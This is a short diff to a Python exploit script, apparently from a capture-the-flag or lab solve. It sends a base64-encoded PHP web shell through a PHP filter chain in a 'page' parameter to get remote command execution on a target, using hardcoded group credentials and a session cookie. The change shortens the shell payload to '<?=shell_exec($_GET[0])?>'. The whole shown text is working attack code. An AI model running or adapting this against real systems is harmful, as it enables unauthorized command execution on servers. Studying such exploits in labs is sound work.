@@ -244,12 +244,12 @@ FILTER_CHAIN = None
 def run_www_command(session_id: str, command: str) -> str:
     global FILTER_CHAIN
     if FILTER_CHAIN is None:
-        code = "<?php echo shell_exec($_GET['cmd']); ?>"
+        code = "<?=shell_exec($_GET[0])?>"
         encoded = base64.b64encode(code.encode()).decode().replace("=", "")
         FILTER_CHAIN = generate_filter_chain(encoded)
     response = requests.get(
         DEVELOPERS + "/index.php",
-        params={"page": FILTER_CHAIN, "cmd": command},
+        params={"page": FILTER_CHAIN, "0": command},
         auth=("developers_group", "r0cket"),
         cookies={"PHPSESSID": session_id},
         timeout=40
